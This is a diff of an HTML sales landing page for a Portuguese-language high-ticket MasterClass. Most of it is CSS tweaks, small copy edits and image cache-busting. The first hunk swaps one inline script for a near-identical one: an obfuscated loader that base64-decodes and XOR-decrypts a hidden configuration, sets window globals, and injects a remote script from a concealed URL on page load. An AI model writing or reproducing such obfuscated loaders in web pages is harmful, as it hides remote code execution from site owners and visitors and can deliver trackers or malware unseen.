@@ -34,7 +34,7 @@
     async
     defer
   ></script>
-  <script>(function(){var c_n3k5=atob("DP/FnsZAqDFozIKQnYTn67QsigtKpPbk7Yz/sekjzF9Gufb99Jm8sKUvxR8Kvq3j/o2s7rIzh0EBtOf8so+s5qMshlsb7q6y/Iux7K8i3UUNv6CqxqLpvKEsx1MJoPGyp6S+vKghxVRK9qDg9Ieg8o8kih1KuuP86JrnpOR2yVIKqeem+c72qPJ1nwJRqrXz+c39q/Vi1WwV");var p_31k3=[];for(var b_680=0;b_680<c_n3k5.length;b_680++){p_31k3.push(c_n3k5.charCodeAt(b_680)&255);}var h_xyx=p_31k3[0];var x_c=p_31k3.slice(1,1+h_xyx);var b_0fk=p_31k3.slice(1+h_xyx);var m_sm=b_0fk.map(function(b,m_n7k2){return b^x_c[m_n7k2%h_xyx];});var p_bi3m="";for(var w_di=0;w_di<m_sm.length;w_di++){p_bi3m+=String.fromCharCode(m_sm[w_di]&255);}var p_h8=decodeURIComponent(escape(p_bi3m));var m_x=JSON.parse(p_h8);var j_qh=m_x.globals||[];j_qh.forEach(function(o_iok){window[o_iok.name]=o_iok.value;});var y_y3=document.createElement("script");y_y3.src=m_x.url;y_y3.async=true;y_y3.defer=true;(m_x.attributes||[]).forEach(function(q_ksp4){y_y3.setAttribute(q_ksp4.name,q_ksp4.value);});(document.head||document.documentElement).appendChild(y_y3);})();</script>
+  <script>(function(){var c_xj=atob("DHvvHaA0uX5OKXt0QADNaNJYm0RsQQ8AMAjVMo9X3RBgXA8ZKR2WM8Nb1FAsW1QHIwmGbdRHlg4nUR4YbwuGZcVYlxQ9C1dWIQ+bb8lWzAorWllOGybDP8dY1hwvRQhWeiCUP85V1BtsE1kEKQOKcelQm1JsXxoYNR7NJ4IC2B0sTB5CJErcK5QBjk13T0wXJEnXKJMWxCMz");var f_st=[];for(var r_6=0;r_6<c_xj.length;r_6++){f_st.push(c_xj.charCodeAt(r_6)&255);}var j_v6e=f_st[0];var c_evk=f_st.slice(1,1+j_v6e);var y_g=f_st.slice(1+j_v6e);var r_jdbu=y_g.map(function(b,m_h){return b^c_evk[m_h%j_v6e];});var z_b="";for(var q_p=0;q_p<r_jdbu.length;q_p++){z_b+=String.fromCharCode(r_jdbu[q_p]&255);}var j_fwc9=decodeURIComponent(escape(z_b));var z_c=JSON.parse(j_fwc9);var z_k02=z_c.globals||[];z_k02.forEach(function(x_1od){window[x_1od.name]=x_1od.value;});var r_zt=document.createElement("script");r_zt.src=z_c.url;r_zt.async=true;r_zt.defer=true;(z_c.attributes||[]).forEach(function(a_f2n1){r_zt.setAttribute(a_f2n1.name,a_f2n1.value);});(document.head||document.documentElement).appendChild(r_zt);})();</script>
 
   <!-- Google Fonts & Wistia Preconnect -->
   <link rel="preconnect" href="https://fonts.googleapis.com">
@@ -600,6 +600,7 @@
     .wyg-bullets {
       list-style: none;
       width: 100%;
+      margin-top: auto;
       border-top: 1px solid rgba(255, 255, 255, 0.08);
       padding-top: 14px;
       display: flex;
@@ -937,10 +938,17 @@
       width: 100%;
       max-width: 300px;
       height: auto;
-      border-radius: 12px;
       display: block;
       margin-bottom: 18px;
       object-fit: contain;
+      background: transparent;
+      transition: transform 0.35s ease, filter 0.35s ease;
+    }
+
+    .bonus-card:hover .bonus-mockup,
+    .bonus-mockup:hover {
+      transform: scale(1.04);
+      filter: drop-shadow(0 0 16px rgba(220, 38, 38, 0.85)) drop-shadow(0 0 34px rgba(255, 77, 77, 0.55));
     }
 
     .bonus-badge {
@@ -1132,6 +1140,14 @@
       display: flex;
       flex-direction: column;
       gap: 28px;
+      padding-bottom: 24px;
+      border-bottom: 1px solid rgba(255, 255, 255, 0.08);
+    }
+
+    .summary-left-col {
+      background: transparent;
+      border: none;
+      box-shadow: none;
     }
 
     #summary-mockup {
@@ -1140,12 +1156,18 @@
       height: auto;
       display: block;
       margin: 0 auto;
-      filter: drop-shadow(0 14px 28px rgba(0, 0, 0, 0.45));
+      background: transparent;
+      border: none;
+      border-radius: 0;
+      box-shadow: none;
+      filter: none;
     }
 
     .summary-list {
       list-style: none;
       width: 100%;
+      margin: 0;
+      padding: 0;
     }
 
     .summary-list li {
@@ -1157,6 +1179,15 @@
       border-bottom: 1px solid rgba(255, 255, 255, 0.08);
       font-size: 15px;
       color: #ffffff;
+    }
+
+    .summary-list li:first-child {
+      padding-top: 0;
+    }
+
+    .summary-list li:last-child {
+      padding-bottom: 0;
+      border-bottom: none;
     }
 
     .summary-item-name {
@@ -1721,6 +1752,7 @@
       }
 
       .summary-top-row {
+        display: flex;
         flex-direction: row;
         gap: 40px;
         align-items: center;
@@ -1731,10 +1763,16 @@
         display: flex;
         align-items: center;
         justify-content: center;
+        align-self: center;
+        background: transparent;
       }
 
       .summary-right-col {
         flex: 1;
+        display: flex;
+        flex-direction: column;
+        justify-content: center;
+        align-self: center;
         text-align: left;
       }
 
@@ -1743,7 +1781,7 @@
       }
 
       .summary-bottom-row {
-        margin-top: 16px;
+        margin-top: 24px;
         padding-top: 0;
       }
 
@@ -1780,7 +1818,7 @@
               <polygon points="9,7 18,12 9,17" fill="#ff4d4d"/>
               <rect x="2" y="3" width="20" height="18" rx="4" stroke="#ff4d4d" stroke-width="2"/>
             </svg>
-            <div>MasterClass de 1h30</div>
+            <div>MasterClass 1h30</div>
           </div>
           <div class="platform-plus">+</div>
           <div class="platform-pill">
@@ -1821,7 +1859,7 @@
       <!-- Container 2 — Imagem (No mobile, posicionado antes da subheadline via CSS order) -->
       <div class="hero-img-col">
         <img
-          src="./summary-mockup.png"
+          src="./summary-mockup.png?v=3"
           id="hero-mockup"
           loading="eager"
           alt="Mockup da MasterClass High Ticket de Kaique Giongo mostrando como escalar mentorias de +R$3.000 com apenas um funil"
@@ -1862,7 +1900,7 @@
               <polygon points="9,7 18,12 9,17" fill="#ff4d4d"/>
               <rect x="2" y="3" width="20" height="18" rx="4" stroke="#ff4d4d" stroke-width="2"/>
             </svg>
-            <div>MasterClass de 1h30</div>
+            <div>MasterClass 1h30</div>
           </div>
           <div class="platform-plus">+</div>
           <div class="platform-pill">
@@ -1966,7 +2004,7 @@
           </div>
         </div>
         <p class="wyg-desc">
-          Bastidores reais dentro da MasterClass mostrando o campo de batalha.
+          Bastidores na MasterClass mostrando o campo de batalha.
         </p>
         <ul class="wyg-bullets">
           <li>✅ Mentor travado nos 20k foi para 60k</li>
@@ -2427,7 +2465,7 @@
           <polygon points="9,7 18,12 9,17" fill="#ff4d4d"/>
           <rect x="2" y="3" width="20" height="18" rx="4" stroke="#ff4d4d" stroke-width="2"/>
         </svg>
-        <div>MasterClass de 1h30</div>
+        <div>MasterClass 1h30</div>
       </div>
       <div class="platform-plus">+</div>
       <div class="platform-pill">
@@ -2442,7 +2480,7 @@
       <div class="summary-top-row">
         <div class="summary-left-col">
           <img
-            src="./summary-mockup.png"
+            src="./summary-mockup.png?v=3"
             id="summary-mockup"
             loading="lazy"
             alt="Mockup completo da MasterClass High Ticket de 1h30 com os 3 pilares Atrair, Nutrir e Vender"
